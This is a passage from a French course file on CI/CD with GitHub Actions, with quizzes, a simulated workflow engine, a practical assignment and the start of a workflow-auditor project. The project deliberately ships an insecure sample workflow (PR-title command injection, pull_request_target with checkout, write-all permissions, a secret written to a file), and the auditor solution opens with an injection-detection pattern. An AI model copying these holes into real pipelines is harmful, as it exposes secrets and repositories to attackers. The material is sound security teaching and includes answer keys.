+            "relectures": [("sam", "b2", "approuvé"), ("lea", "c3", "approuvé"), ("noor", "c3", "changements demandés"), ("noor", "c3", "approuvé"), ("ines", "b2", "changements demandés")]}
+      REGLES = {"controles_requis": ["qualite", "tests", "image"], "approbations": 2, "invalider_anciennes": True}
+      print(peut_fusionner(PR, REGLES))
+      print(peut_fusionner(PR, dict(REGLES, invalider_anciennes=False, controles_requis=["qualite", "tests"])))
+    explanations:
+      1: "La fonction reçoit la PR et les règles."
+      2: "Le dernier commit et les raisons de refus."
+      3: "Le dernier statut de chaque contrôle."
+      4: "Chaque exécution."
+      5: "Sur la tête seulement."
+      6: "La plus récente remplace les précédentes."
+      7: "Chaque contrôle requis."
+      8: "Jamais exécuté sur la tête."
+      9: "Raison."
+      10: "Exécuté sans succès."
+      11: "Raison."
+      12: "Le dernier avis de chaque relecteur."
+      13: "Chaque relecture."
+      14: "Pas l'auteur, et sur la tête si les anciennes sont invalidées."
+      15: "Le plus récent remplace les précédents."
+      16: "Les relecteurs qui demandent des changements."
+      17: "Le nombre d'approbations."
+      18: "Insuffisant."
+      19: "Raison."
+      20: "Fusion possible s'il n'y a aucune raison."
+      23: "Une PR de trois commits."
+      24: "Des contrôles relancés, dont un ancien."
+      25: "Des relectures, dont une auto-approbation."
+      26: "Les règles."
+      27: "Refusée - image manquante sur la tête, une seule approbation valable."
+      28: "Avec les anciennes relectures : sam approuve mais ines demande des changements."
+    check: |
+      ok, r = peut_fusionner(PR, REGLES)
+      assert not ok and r == ["contrôle image manquant", "approbations : 1/2"]
+      ok2, r2 = peut_fusionner(PR, dict(REGLES, invalider_anciennes=False, controles_requis=["qualite", "tests"]))
+      assert not ok2 and r2 == ["changements demandés par ines"]
+      PR2 = dict(PR, relectures=PR["relectures"] + [("ines", "c3", "approuvé")], controles=PR["controles"] + [("c3", "image", "attente")])
+      assert peut_fusionner(PR2, REGLES) == (False, ["contrôle image en attente"])
+      PR3 = dict(PR2, controles=PR2["controles"] + [("c3", "image", "succès")])
+      assert peut_fusionner(PR3, REGLES) == (True, [])
+
+quizzes:
+  # ---------------------------------------------------------------------- Quiz formatif (section 8)
+  - kind: validation
+    title: Quiz de validation
+    description: Six questions corrigées immédiatement. Ce quiz ne compte pas pour la validation du chapitre.
+    questions:
+      - type: single
+        prompt: Quelle est la différence entre intégration continue et livraison continue ?
+        choices:
+          - text: La CI vérifie chaque modification avant la fusion ; la CD construit et publie l'artefact après.
+            correct: true
+          - text: Ce sont deux noms de la même chose.
+          - text: La CI déploie en production, la CD teste.
+          - text: La CD remplace les tests.
+        explanation: Le déploiement continu va jusqu'à la mise en production automatique.
+        review: theorie
+      - type: single
+        prompt: Dans un workflow, quand deux jobs s'exécutent-ils l'un après l'autre ?
+        choices:
+          - text: Quand l'un déclare l'autre dans needs.
+            correct: true
+          - text: Toujours, dans l'ordre du fichier.
+          - text: Jamais.
+          - text: Quand ils utilisent la même machine.
+        explanation: Sans needs, les jobs sont parallèles.
+        review: theorie
+      - type: single
+        prompt: Pourquoi le job image est-il ignoré sur la pull request dans le code commenté ?
+        choices:
+          - text: Sa condition if exige un événement push.
+            correct: true
+          - text: Le cache était vide.
+          - text: Un test a échoué.
+          - text: Le secret était absent.
+        explanation: On ne publie qu'après la fusion.
+        review: code
+      - type: single
+        prompt: Que fait fail-fast quand une combinaison de la matrice échoue ?
+        choices:
+          - text: Il annule les combinaisons restantes.
+            correct: true
+          - text: Il relance la combinaison.
+          - text: Il ignore l'échec.
+          - text: Il ajoute une combinaison.
+        explanation: Pratique pour économiser du temps, moins pour diagnostiquer.
+        review: demo
+      - type: single
+        prompt: Pourquoi la clé de cache inclut-elle une empreinte de requirements.txt ?
+        choices:
+          - text: Pour ne jamais restaurer des paquets obsolètes après un changement de dépendances.
+            correct: true
+          - text: Pour chiffrer le cache.
+          - text: Pour accélérer Git.
+          - text: Parce que GitHub l'impose.
+        explanation: C'est le rôle de hashFiles.
+        review: demo
+      - type: single
+        prompt: GitHub masque-t-il un secret affiché à l'envers dans un journal ?
+        choices:
+          - text: Non, seule la valeur exacte est masquée.
+            correct: true
+          - text: Oui, toutes les variantes.
+          - text: Oui, si le dépôt est privé.
+          - text: Les secrets ne peuvent pas être affichés.
+        explanation: Il ne faut jamais afficher un secret.
+        review: demo
+
+  # ---------------------------------------------------------------------- Évaluation finale (section 12)
+  - kind: final
+    title: Évaluation finale du chapitre
+    description: Douze questions. Le score minimum affiché en haut du chapitre débloque le chapitre suivant.
+    questions:
+      - type: single
+        prompt: Où se trouvent les fichiers de workflow GitHub Actions ?
+        choices:
+          - text: Dans .github/workflows/
+            correct: true
+          - text: À la racine du dépôt.
+          - text: Dans .git/hooks/
+          - text: Dans les paramètres du dépôt uniquement.
+        explanation: Un fichier YAML par workflow.
+        review: theorie
+      - type: single
+        prompt: À quoi sert le filtre paths d'un déclencheur ?
+        choices:
+          - text: À ne déclencher le workflow que si certains fichiers ont changé.
+            correct: true
+          - text: À choisir le dossier de travail.
+          - text: À lister les fichiers à mettre en cache.
+          - text: À exclure des branches.
+        explanation: paths-ignore fait l'inverse.
+        review: explications
+      - type: single
+        prompt: Combien de jobs produit une matrice python ["3.11", "3.12"] × os ["ubuntu", "windows"] avec une exclusion ?
+        choices:
+          - text: "3"
+            correct: true
+          - text: "4"
+          - text: "2"
+          - text: "5"
+        explanation: Quatre combinaisons moins une.
+        review: explications
+      - type: single
+        prompt: Qu'affiche ce programme ?
+        code: |
+          vagues = [["lint", "types"], ["tests"], ["image"]]
+          durees = {"lint": 1, "types": 3, "tests": 6, "image": 5}
+          print(sum(max(durees[j] for j in v) for v in vagues))
+        choices:
+          - text: "14"
+            correct: true
+          - text: "15"
+          - text: "11"
+          - text: "6"
+        explanation: Les jobs d'une vague tournent en parallèle - 3 + 6 + 5.
+        review: code
+      - type: single
+        prompt: Comment rendre les contrôles de la CI réellement obligatoires avant une fusion ?
+        choices:
+          - text: Activer la protection de branche avec des contrôles requis.
+            correct: true
+          - text: Ajouter un commentaire dans le README.
+          - text: Mettre fail-fast à false.
+          - text: Utiliser un cache.
+        explanation: Sans protection, on peut fusionner malgré un échec.
+        review: theorie
+      - type: single
+        prompt: Que fait pytest --cov=app --cov-fail-under=80 si la couverture est de 74 % ?
+        choices:
+          - text: Il échoue, même si tous les tests passent.
+            correct: true
+          - text: Il réussit avec un avertissement.
+          - text: Il ignore la couverture.
+          - text: Il supprime les fichiers non couverts.
+        explanation: Le job échoue et bloque la fusion.
+        review: demo
+      - type: single
+        prompt: Quelles étiquettes reçoit une image construite pour l'étiquette Git v1.4.2 dans la démonstration ?
+        choices:
+          - text: sha-…, 1.4.2, 1.4 et latest
+            correct: true
+          - text: Seulement latest
+          - text: Seulement v1.4.2
+          - text: main et latest
+        explanation: Le commit, la version, la version mineure et latest.
+        review: demo
+      - type: single
+        prompt: Quelle étiquette d'image un déploiement doit-il référencer ?
+        choices:
+          - text: Une étiquette immuable, comme 1.4.2 ou sha-…
+            correct: true
+          - text: latest
+          - text: main
+          - text: N'importe laquelle.
+        explanation: latest change à chaque publication.
+        review: theorie
+      - type: single
+        prompt: Pourquoi épingler une action tierce sur un SHA de commit ?
+        choices:
+          - text: Une étiquette comme v2 peut être déplacée vers du code malveillant ; un SHA est immuable.
+            correct: true
+          - text: Pour aller plus vite.
+          - text: Parce que les étiquettes sont interdites.
+          - text: Pour réduire le cache.
+        explanation: C'est une protection de la chaîne d'approvisionnement.
+        review: theorie
+      - type: single
+        prompt: Pourquoi est-il dangereux d'écrire ${{ github.event.pull_request.title }} dans une commande run ?
+        choices:
+          - text: Le titre est contrôlé par l'auteur de la PR et peut injecter des commandes.
+            correct: true
+          - text: Le titre peut être trop long.
+          - text: Ce n'est pas autorisé par YAML.
+          - text: Le titre n'existe pas.
+        explanation: Passez-le par une variable d'environnement, jamais directement dans le script.
+        review: theorie
+      - type: multiple
+        prompt: Quelles pratiques protègent les secrets dans un workflow ?
+        choices:
+          - text: Ne jamais afficher un secret.
+            correct: true
+          - text: Restreindre les permissions du GITHUB_TOKEN.
+            correct: true
+          - text: Utiliser la fédération OIDC pour le cloud.
+            correct: true
+          - text: Mettre les secrets dans le fichier workflow.
+        explanation: Les secrets se déclarent dans les paramètres du dépôt ou d'un environnement.
+        review: theorie
+      - type: truefalse
+        prompt: Dans le TP, le job image s'exécute aussi sur les pull requests.
+        choices:
+          - text: Vrai
+          - text: Faux
+            correct: true
+        explanation: Sa condition exclut l'événement pull_request.
+        review: tp
+
+assignments:
+  # ---------------------------------------------------------------------- TP (section 9)
+  - key: m11-c04-tp-pipeline-complet
+    kind: tp
+    title: Le pipeline complet d'une API de prédiction
+    expected: "Pipeline : 3 événements, 14 jobs exécutés, 0 échec, 6 étiquettes publiées"
+    estimated_hours: 1
+    context: |
+      Vous écrivez le pipeline CI/CD de l'API de prévision : contrôles sur chaque pull request, publication d'une image après la fusion et à chaque version. Le bloc ci-dessous fournit le moteur de workflows simulé, les commandes du dépôt (dont un test de non-régression du modèle) et trois événements à rejouer.
+
+      ```python-run
+      # Un moteur de workflows miniature, sur le modèle de GitHub Actions : déclencheurs, jobs, dépendances (needs),
+      # matrices, conditions, cache, secrets masqués. Les workflows sont des dictionnaires (ce que donnerait le YAML),
+      # et les commandes sont simulées par des fonctions Python.
+      import fnmatch
+      import itertools
+      import re
+
+
+      def declenche(workflow, evenement):
+          """evenement = {"type": "push" | "pull_request" | "tag", "branche": ..., "fichiers": [...], "tag": ...}."""
+          regles = workflow["on"].get(evenement["type"])
+          if regles is None:
+              return False
+          if "branches" in regles and not any(fnmatch.fnmatch(evenement.get("branche", ""), b) for b in regles["branches"]):
+              return False
+          if "tags" in regles and not any(fnmatch.fnmatch(evenement.get("tag", ""), t) for t in regles["tags"]):
+              return False
+          if "paths" in regles and not any(fnmatch.fnmatch(f, p) for f in evenement["fichiers"] for p in regles["paths"]):
+              return False
+          if "paths-ignore" in regles and all(any(fnmatch.fnmatch(f, p) for p in regles["paths-ignore"]) for f in evenement["fichiers"]):
+              return False
+          return True
+
+
+      def ordre_jobs(jobs):
+          ordre, faits = [], set()
+          while len(ordre) < len(jobs):
+              prets = [j for j in sorted(jobs) if j not in faits and all(d in faits for d in jobs[j].get("needs", []))]
+              if not prets:
+                  raise ValueError("dépendances circulaires entre jobs")
+              ordre += prets
+              faits |= set(prets)
+          return ordre
+
+
+      def developper_matrice(job):
+          matrice = job.get("strategy", {}).get("matrix")
+          if not matrice:
+              return [{}]
+          cles = [k for k in matrice if k not in ("include", "exclude")]
+          combinaisons = [dict(zip(cles, valeurs)) for valeurs in itertools.product(*(matrice[k] for k in cles))]
+          combinaisons = [c for c in combinaisons if not any(all(c.get(k) == v for k, v in e.items()) for e in matrice.get("exclude", []))]
+          return combinaisons + list(matrice.get("include", []))
+
+
+      def substituer(texte, contexte):
+          def valeur(m):
+              chemin = m.group(1).strip().split(".")
+              v = contexte
+              for cle in chemin:
+                  v = v.get(cle, "") if isinstance(v, dict) else ""
+              return str(v)
+          return re.sub(r"\$\{\{\s*([\w.\-]+)\s*\}\}", valeur, texte)
+
+
+      def evaluer_condition(condition, contexte):
+          if condition in (None, ""):
+              return True
+          texte = substituer(condition.replace("${{", "").replace("}}", ""), contexte)
+          m = re.fullmatch(r"\s*([\w.]+)\s*(==|!=)\s*'([^']*)'\s*", texte)
+          if not m:
+              raise ValueError(f"condition non prise en charge : {condition}")
+          cle, op, attendu = m.groups()
+          v = contexte
+          for morceau in cle.split("."):
+              v = v.get(morceau, "") if isinstance(v, dict) else ""
+          return (str(v) == attendu) == (op == "==")
+
+
+      class Executeur:
+          """Exécute un workflow déclenché : commandes simulées, cache, secrets masqués dans les journaux."""
+
+          def __init__(self, commandes, secrets=None, cache=None):
+              self.commandes, self.secrets = commandes, secrets or {}
+              self.cache = cache if cache is not None else {}
+              self.journal, self.duree = [], 0.0
+
+          def _ecrire(self, ligne):
+              for s in self.secrets.values():
+                  ligne = ligne.replace(s, "***")
+              self.journal.append(ligne)
+
+          def lancer(self, workflow, evenement):
+              if not declenche(workflow, evenement):
+                  return {"declenche": False}
+              resultats, contexte_base = {}, {"github": {"event_name": evenement["type"], "ref_name": evenement.get("branche") or evenement.get("tag", ""),
+                                                          "sha": evenement.get("sha", "0000000")}, "secrets": self.secrets}
+              for nom in ordre_jobs(workflow["jobs"]):
+                  job = workflow["jobs"][nom]
+                  if any(resultats[d] != "succès" for d in job.get("needs", [])):
+                      resultats[nom] = "ignoré"
+                      self._ecrire(f"[{nom}] ignoré : une dépendance a échoué")
+                      continue
+                  if not evaluer_condition(job.get("if"), contexte_base):
+                      resultats[nom] = "ignoré"
+                      self._ecrire(f"[{nom}] ignoré : condition fausse")
+                      continue
+                  statuts = []
+                  fail_fast = job.get("strategy", {}).get("fail-fast", True)
+                  for combinaison in developper_matrice(job):
+                      if fail_fast and "échec" in statuts:
+                          statuts.append("annulé")
+                          continue
+                      statuts.append(self._executer_job(nom, job, dict(contexte_base, matrix=combinaison)))
+                  resultats[nom] = "succès" if all(s == "succès" for s in statuts) else "échec"
+              return {"declenche": True, "jobs": resultats, "duree": round(self.duree, 1)}
+
+          def _executer_job(self, nom, job, contexte):
+              etiquette = nom + (" (" + ", ".join(f"{k}={v}" for k, v in contexte["matrix"].items()) + ")" if contexte["matrix"] else "")
+              for etape in job["steps"]:
+                  if "uses" in etape and etape["uses"].startswith("actions/cache"):
+                      cle = substituer(etape["with"]["key"], contexte)
+                      touche = cle in self.cache
+                      self.cache[cle] = True
+                      contexte = dict(contexte, cache_touche=touche)
+                      self._ecrire(f"[{etiquette}] cache {'trouvé' if touche else 'absent'} : {cle}")
+                      continue
+                  if "uses" in etape:
+                      self.duree += 1
+                      continue
+                  commande = substituer(etape["run"], contexte)
+                  outil = commande.split()[0]
+                  code, sortie, duree = self.commandes[outil](commande, contexte)
+                  self.duree += duree
+                  self._ecrire(f"[{etiquette}] $ {commande} → {sortie}")
+                  if code != 0:
+                      self._ecrire(f"[{etiquette}] échec (code {code})")
+                      return "échec"
+              return "succès"
+
+
+      # ---------------------------------------------------------------------------- le dépôt de l'API de prédiction et ses commandes simulées
+      PUBLIEES = []                                                              # les images envoyées au registre
+
+      def etiquettes_image(ctx, image="ghcr.io/equipe/prevision-api"):
+          tags = [f"sha-{ctx['github']['sha'][:7]}"]
+          m = re.fullmatch(r"v(\d+)\.(\d+)\.(\d+)", ctx["github"]["ref_name"])
+          if m:
+              tags += [".".join(m.groups()), ".".join(m.groups()[:2]), "latest"]
+          elif ctx["github"]["ref_name"] == "main":
+              tags.append("main")
+          return [f"{image}:{t}" for t in tags]
+
+      def commande_simulee(nom, duree, sortie="ok"):
+          return lambda commande, ctx: (0, sortie, duree)
+
+      def pytest_tp(commande, ctx):
+          if "tests/modele" in commande:                                         # test de non-régression du modèle sur un jeu de référence
+              return 0, "MAE de référence 3.58 ≤ 3.70 : modèle non dégradé", 20
+          return 0, f"142 réussis, couverture 86 % (python {ctx['matrix'].get('python', '3.12')})", 35
+
+      def docker_tp(commande, ctx):
+          action = commande.split()[1]
+          if action == "build":
+              return 0, "image construite", 60
+          if action == "push":
+              tags = etiquettes_image(ctx)
+              PUBLIEES.extend(tags)
+              return 0, f"{len(tags)} étiquettes publiées : " + ", ".join(t.split(":")[1] for t in tags), 15
+          return 0, "connecté", 2
+
+      COMMANDES_TP = {"pip": commande_simulee("pip", 4, "installé"), "ruff": commande_simulee("ruff", 2, "aucun problème"),
+                      "mypy": commande_simulee("mypy", 8, "aucune erreur de type"), "pytest": pytest_tp, "docker": docker_tp,
+                      "pip-audit": commande_simulee("pip-audit", 6, "aucune vulnérabilité connue")}
+      EVENEMENTS = [
+          ("pull request", {"type": "pull_request", "branche": "main", "fichiers": ["app/modele.py", "tests/test_api.py"], "sha": "5be71c0a9"}),
+          ("fusion sur main", {"type": "push", "branche": "main", "fichiers": ["app/modele.py", "tests/test_api.py"], "sha": "5be71c0a9"}),
+          ("étiquette v1.5.0", {"type": "tag", "tag": "v1.5.0", "fichiers": [], "sha": "5be71c0a9"}),
+      ]
+      print("commandes disponibles :", sorted(COMMANDES_TP))
+      ```
+    objectives:
+      - Écrire un workflow avec déclencheurs, jobs, dépendances et matrice
+      - Intégrer qualité, sécurité, tests et non-régression du modèle
+      - Publier l'image seulement après la fusion ou sur une version
+    steps:
+      - title: Les déclencheurs
+        instructions: |
+          Pull request vers `main` ; push sur `main` sauf documentation (`paths-ignore`) ; étiquettes `v*.*.*`. Permissions minimales par défaut.
+      - title: Les contrôles
+        instructions: |
+          Quatre jobs : `qualite` (ruff, mypy), `securite` (pip-audit), `tests` (matrice Python 3.11 et 3.12, cache, couverture minimale) et `modele` (test de non-régression), les deux derniers après `qualite`.
+      - title: La publication
+        instructions: |
+          Un job `image` qui dépend des trois autres, ne s'exécute pas sur les pull requests, a le droit d'écrire dans le registre, et construit puis publie l'image. Rejouez les trois événements et comptez les jobs exécutés et les étiquettes publiées.
+    deliverables:
+      - Le workflow (dictionnaire Python, puis sa traduction YAML)
+      - Le bilan des trois événements
+    criteria:
+      - {label: Déclencheurs et permissions, points: 20}
+      - {label: Jobs de contrôle, points: 35}
+      - {label: Publication, points: 25}
+      - {label: Bilan, points: 20}
+    solution: |
+      **Résultat attendu** : quatre jobs sur la pull request (l'image est ignorée), cinq sur la fusion et cinq sur l'étiquette, soit quatorze jobs, aucun échec ; deux étiquettes publiées après la fusion (`sha-5be71c0`, `main`) et quatre pour la version (`sha-5be71c0`, `1.5.0`, `1.5`, `latest`).
+
+      ```python
+      WORKFLOW_TP = {
+          "name": "pipeline",
+          "on": {"pull_request": {"branches": ["main"]}, "push": {"branches": ["main"], "paths-ignore": ["docs/**", "*.md"]},
+                 "tag": {"tags": ["v*.*.*"]}},
+          "permissions": {"contents": "read"},
+          "jobs": {
+              "qualite": {"runs-on": "ubuntu-latest", "steps": [
+                  {"uses": "actions/checkout@v4"}, {"run": "pip install ruff mypy"}, {"run": "ruff check ."}, {"run": "mypy app"}]},
+              "securite": {"runs-on": "ubuntu-latest", "steps": [
+                  {"uses": "actions/checkout@v4"}, {"run": "pip install pip-audit"}, {"run": "pip-audit -r requirements.txt"}]},
+              "tests": {"runs-on": "ubuntu-latest", "needs": ["qualite"], "strategy": {"matrix": {"python": ["3.11", "3.12"]}}, "steps": [
+                  {"uses": "actions/checkout@v4"}, {"uses": "actions/cache@v4", "with": {"key": "pip-${{ matrix.python }}-7d1e"}},
+                  {"run": "pip install -r requirements.txt"}, {"run": "pytest tests --cov=app --cov-fail-under=80"}]},
+              "modele": {"runs-on": "ubuntu-latest", "needs": ["qualite"], "steps": [
+                  {"uses": "actions/checkout@v4"}, {"run": "pip install -r requirements.txt"}, {"run": "pytest tests/modele -m regression"}]},
+              "image": {"runs-on": "ubuntu-latest", "needs": ["tests", "modele", "securite"], "if": "github.event_name != 'pull_request'",
+                        "permissions": {"contents": "read", "packages": "write"}, "steps": [
+                  {"uses": "actions/checkout@v4"}, {"uses": "docker/login-action@v3"},
+                  {"run": "docker build -t prevision-api ."}, {"run": "docker push prevision-api"}]},
+          },
+      }
+
+      cache_tp, executes, echecs = {}, 0, 0
+      for titre, evenement in EVENEMENTS:
+          ex = Executeur(COMMANDES_TP, {"GHCR_TOKEN": "ghp_x7Yt2"}, cache_tp)
+          r = ex.lancer(WORKFLOW_TP, evenement)
+          executes += sum(1 for v in r["jobs"].values() if v != "ignoré")
+          echecs += sum(1 for v in r["jobs"].values() if v == "échec")
+          print(f"{titre:<18} {r['jobs']}  ({r['duree']} s cumulées)")
+          for ligne in ex.journal:
+              if "docker push" in ligne or "regression" in ligne:
+                  print("   ", ligne)
+      print(f"Pipeline : {len(EVENEMENTS)} événements, {executes} jobs exécutés, {echecs} échec, {len(PUBLIEES)} étiquettes publiées")
+      ```
+
+      **Traduction YAML du job image**
+
+      ```yaml
+        image:
+          needs: [tests, modele, securite]
+          if: github.event_name != 'pull_request'
+          runs-on: ubuntu-latest
+          permissions: {contents: read, packages: write}
+          steps:
+            - uses: actions/checkout@v4
+            - uses: docker/login-action@v3
+              with: {registry: ghcr.io, username: "${{ github.actor }}", password: "${{ secrets.GITHUB_TOKEN }}"}
+            - uses: docker/metadata-action@v5
+              id: meta
+              with: {images: ghcr.io/equipe/prevision-api, tags: "type=sha\ntype=semver,pattern={{version}}\ntype=semver,pattern={{major}}.{{minor}}"}
+            - uses: docker/build-push-action@v6
+              with: {push: true, tags: "${{ steps.meta.outputs.tags }}"}
+      ```
+
+      **Explications**
+
+      - `securite` n'attend pas `qualite` : les deux tournent en parallèle dès le début.
+      - Le test de non-régression du modèle vérifie qu'un changement de code ne dégrade pas la qualité des prédictions sur un jeu de référence figé ; c'est le pendant, pour la data, des tests unitaires.
+      - Dans le vrai GitHub Actions, les étiquettes déclenchent `on: push: tags: ["v*.*.*"]` ; le simulateur utilise un type d'événement `tag` à part pour rester lisible.
+
+  # ---------------------------------------------------------------------- Projet (section 11)
+  - key: m11-c04-projet-auditeur-workflows
+    kind: projet
+    title: Un auditeur de workflows GitHub Actions
+    expected: "Projet validé : 10 tests réussis sur 10"
+    estimated_hours: 4
+    context: |
+      Votre organisation compte des dizaines de dépôts et autant de workflows, écrits à la hâte. Vous allez écrire un auditeur qui repère les problèmes de sécurité et de fiabilité, et attribue un score. Le bloc ci-dessous fournit le moteur de workflows et deux workflows : l'un sain, l'autre risqué.
+
+      ```python-run
+      # Un moteur de workflows miniature, sur le modèle de GitHub Actions : déclencheurs, jobs, dépendances (needs),
+      # matrices, conditions, cache, secrets masqués. Les workflows sont des dictionnaires (ce que donnerait le YAML),
+      # et les commandes sont simulées par des fonctions Python.
+      import fnmatch
+      import itertools
+      import re
+
+
+      def declenche(workflow, evenement):
+          """evenement = {"type": "push" | "pull_request" | "tag", "branche": ..., "fichiers": [...], "tag": ...}."""
+          regles = workflow["on"].get(evenement["type"])
+          if regles is None:
+              return False
+          if "branches" in regles and not any(fnmatch.fnmatch(evenement.get("branche", ""), b) for b in regles["branches"]):
+              return False
+          if "tags" in regles and not any(fnmatch.fnmatch(evenement.get("tag", ""), t) for t in regles["tags"]):
+              return False
+          if "paths" in regles and not any(fnmatch.fnmatch(f, p) for f in evenement["fichiers"] for p in regles["paths"]):
+              return False
+          if "paths-ignore" in regles and all(any(fnmatch.fnmatch(f, p) for p in regles["paths-ignore"]) for f in evenement["fichiers"]):
+              return False
+          return True
+
+
+      def ordre_jobs(jobs):
+          ordre, faits = [], set()
+          while len(ordre) < len(jobs):
+              prets = [j for j in sorted(jobs) if j not in faits and all(d in faits for d in jobs[j].get("needs", []))]
+              if not prets:
+                  raise ValueError("dépendances circulaires entre jobs")
+              ordre += prets
+              faits |= set(prets)
+          return ordre
+
+
+      def developper_matrice(job):
+          matrice = job.get("strategy", {}).get("matrix")
+          if not matrice:
+              return [{}]
+          cles = [k for k in matrice if k not in ("include", "exclude")]
+          combinaisons = [dict(zip(cles, valeurs)) for valeurs in itertools.product(*(matrice[k] for k in cles))]
+          combinaisons = [c for c in combinaisons if not any(all(c.get(k) == v for k, v in e.items()) for e in matrice.get("exclude", []))]
+          return combinaisons + list(matrice.get("include", []))
+
+
+      def substituer(texte, contexte):
+          def valeur(m):
+              chemin = m.group(1).strip().split(".")
+              v = contexte
+              for cle in chemin:
+                  v = v.get(cle, "") if isinstance(v, dict) else ""
+              return str(v)
+          return re.sub(r"\$\{\{\s*([\w.\-]+)\s*\}\}", valeur, texte)
+
+
+      def evaluer_condition(condition, contexte):
+          if condition in (None, ""):
+              return True
+          texte = substituer(condition.replace("${{", "").replace("}}", ""), contexte)
+          m = re.fullmatch(r"\s*([\w.]+)\s*(==|!=)\s*'([^']*)'\s*", texte)
+          if not m:
+              raise ValueError(f"condition non prise en charge : {condition}")
+          cle, op, attendu = m.groups()
+          v = contexte
+          for morceau in cle.split("."):
+              v = v.get(morceau, "") if isinstance(v, dict) else ""
+          return (str(v) == attendu) == (op == "==")
+
+
+      class Executeur:
+          """Exécute un workflow déclenché : commandes simulées, cache, secrets masqués dans les journaux."""
+
+          def __init__(self, commandes, secrets=None, cache=None):
+              self.commandes, self.secrets = commandes, secrets or {}
+              self.cache = cache if cache is not None else {}
+              self.journal, self.duree = [], 0.0
+
+          def _ecrire(self, ligne):
+              for s in self.secrets.values():
+                  ligne = ligne.replace(s, "***")
+              self.journal.append(ligne)
+
+          def lancer(self, workflow, evenement):
+              if not declenche(workflow, evenement):
+                  return {"declenche": False}
+              resultats, contexte_base = {}, {"github": {"event_name": evenement["type"], "ref_name": evenement.get("branche") or evenement.get("tag", ""),
+                                                          "sha": evenement.get("sha", "0000000")}, "secrets": self.secrets}
+              for nom in ordre_jobs(workflow["jobs"]):
+                  job = workflow["jobs"][nom]
+                  if any(resultats[d] != "succès" for d in job.get("needs", [])):
+                      resultats[nom] = "ignoré"
+                      self._ecrire(f"[{nom}] ignoré : une dépendance a échoué")
+                      continue
+                  if not evaluer_condition(job.get("if"), contexte_base):
+                      resultats[nom] = "ignoré"
+                      self._ecrire(f"[{nom}] ignoré : condition fausse")
+                      continue
+                  statuts = []
+                  fail_fast = job.get("strategy", {}).get("fail-fast", True)
+                  for combinaison in developper_matrice(job):
+                      if fail_fast and "échec" in statuts:
+                          statuts.append("annulé")
+                          continue
+                      statuts.append(self._executer_job(nom, job, dict(contexte_base, matrix=combinaison)))
+                  resultats[nom] = "succès" if all(s == "succès" for s in statuts) else "échec"
+              return {"declenche": True, "jobs": resultats, "duree": round(self.duree, 1)}
+
+          def _executer_job(self, nom, job, contexte):
+              etiquette = nom + (" (" + ", ".join(f"{k}={v}" for k, v in contexte["matrix"].items()) + ")" if contexte["matrix"] else "")
+              for etape in job["steps"]:
+                  if "uses" in etape and etape["uses"].startswith("actions/cache"):
+                      cle = substituer(etape["with"]["key"], contexte)
+                      touche = cle in self.cache
+                      self.cache[cle] = True
+                      contexte = dict(contexte, cache_touche=touche)
+                      self._ecrire(f"[{etiquette}] cache {'trouvé' if touche else 'absent'} : {cle}")
+                      continue
+                  if "uses" in etape:
+                      self.duree += 1
+                      continue
+                  commande = substituer(etape["run"], contexte)
+                  outil = commande.split()[0]
+                  code, sortie, duree = self.commandes[outil](commande, contexte)
+                  self.duree += duree
+                  self._ecrire(f"[{etiquette}] $ {commande} → {sortie}")
+                  if code != 0:
+                      self._ecrire(f"[{etiquette}] échec (code {code})")
+                      return "échec"
+              return "succès"
+
+
+      # ---------------------------------------------------------------------------- deux workflows à auditer
+      WF_SAIN = {
+          "name": "ci",
+          "on": {"pull_request": {"branches": ["main"]}, "push": {"branches": ["main"]}},
+          "permissions": {"contents": "read"},
+          "jobs": {
+              "tests": {"runs-on": "ubuntu-latest", "timeout-minutes": 20, "steps": [
+                  {"uses": "actions/checkout@v4"}, {"uses": "actions/setup-python@v5"}, {"run": "pip install -r requirements.txt"}, {"run": "pytest"}]},
+              "image": {"runs-on": "ubuntu-latest", "timeout-minutes": 30, "needs": ["tests"], "if": "github.event_name == 'push'",
+                        "permissions": {"contents": "read", "packages": "write"}, "steps": [
+                  {"uses": "docker/login-action@v3", "with": {"password": "${{ secrets.GITHUB_TOKEN }}"}},
+                  {"uses": "aquasecurity/trivy-action@18f2510ee396bbf400402947b394f2dd8c87dbb0"},
+                  {"run": "docker build -t ghcr.io/equipe/api:${{ github.sha }} . && docker push ghcr.io/equipe/api:${{ github.sha }}"}]},
+          },
+      }
+      WF_RISQUE = {
+          "name": "ci-rapide",
+          "on": {"pull_request_target": {}, "push": {"branches": ["main"]}},
+          "permissions": "write-all",
+          "jobs": {
+              "verifier": {"runs-on": "ubuntu-latest", "steps": [
+                  {"uses": "actions/checkout@main"},
+                  {"run": "echo \"Titre : ${{ github.event.pull_request.title }}\""},
+                  {"uses": "outil-tiers/lint-action@v2"},
+                  {"run": "echo ${{ secrets.DEPLOY_KEY }} > cle && ./deployer.sh"}]},
+              "publier": {"needs": ["verifier", "documentation"], "steps": [
+                  {"run": "docker build -t equipe/api:latest . && docker push equipe/api:latest"}]},
+          },
+      }
+      print("workflows à auditer :", WF_SAIN["name"], "et", WF_RISQUE["name"])
+      ```
+
+      **Fonctionnalités attendues** : une fonction `auditer(workflow)` qui renvoie des constats `(niveau, lieu, message)` triés par gravité (erreur, avertissement, info), et une fonction `score` (100 moins 15 par erreur, 5 par avertissement, 1 par info) :
+
+      1. `pull_request_target` (erreur s'il y a un checkout), absence de contrôle sur les pull requests ;
+      2. permissions absentes ou `write-all` ;
+      3. `runs-on` manquant, `needs` inconnu, absence de `timeout-minutes` ;
+      4. action non épinglée (`@main`, sans version), action tierce non épinglée sur un SHA ;
+      5. injection de données de la PR dans une commande ;
+      6. secret dans une commande, plus grave s'il est affiché ou écrit ;
+      7. image publiée seulement sous `latest` ;
+      8. dix tests.
+    objectives:
+      - Connaître les risques de sécurité des workflows
+      - Automatiser l'audit de configuration
+      - Hiérarchiser des constats
+    deliverables:
+      - Le code de l'auditeur et les tests
+      - Le rapport sur le workflow risqué et sa version corrigée
+    criteria:
+      - {label: Déclencheurs et permissions, points: 20}
+      - {label: Jobs et actions, points: 25}
+      - {label: Injection et secrets, points: 25}
+      - {label: Tests, points: 30}
+    solution: |
+      **Résultats de référence** : le workflow sain obtient 100/100 sans constat ; le workflow risqué obtient 0/100 avec onze constats (sept erreurs, deux avertissements, deux informations) ; les dix tests passent.
+
+      ```python
+      SHA = re.compile(r"[0-9a-f]{40}")
+      OFFICIELS = ("actions/", "docker/", "github/")
+      INJECTABLES = re.compile(r"\$\{\{\s*github\.(event\.(pull_request\.(title|body)|issue\.(title|body)|comment\.body)|head_ref)\s*\}\}")
+      POIDS = {"erreur": 15, "avertissement": 5, "info": 1}
+
+
+      def auditer(wf):
+          constats = []
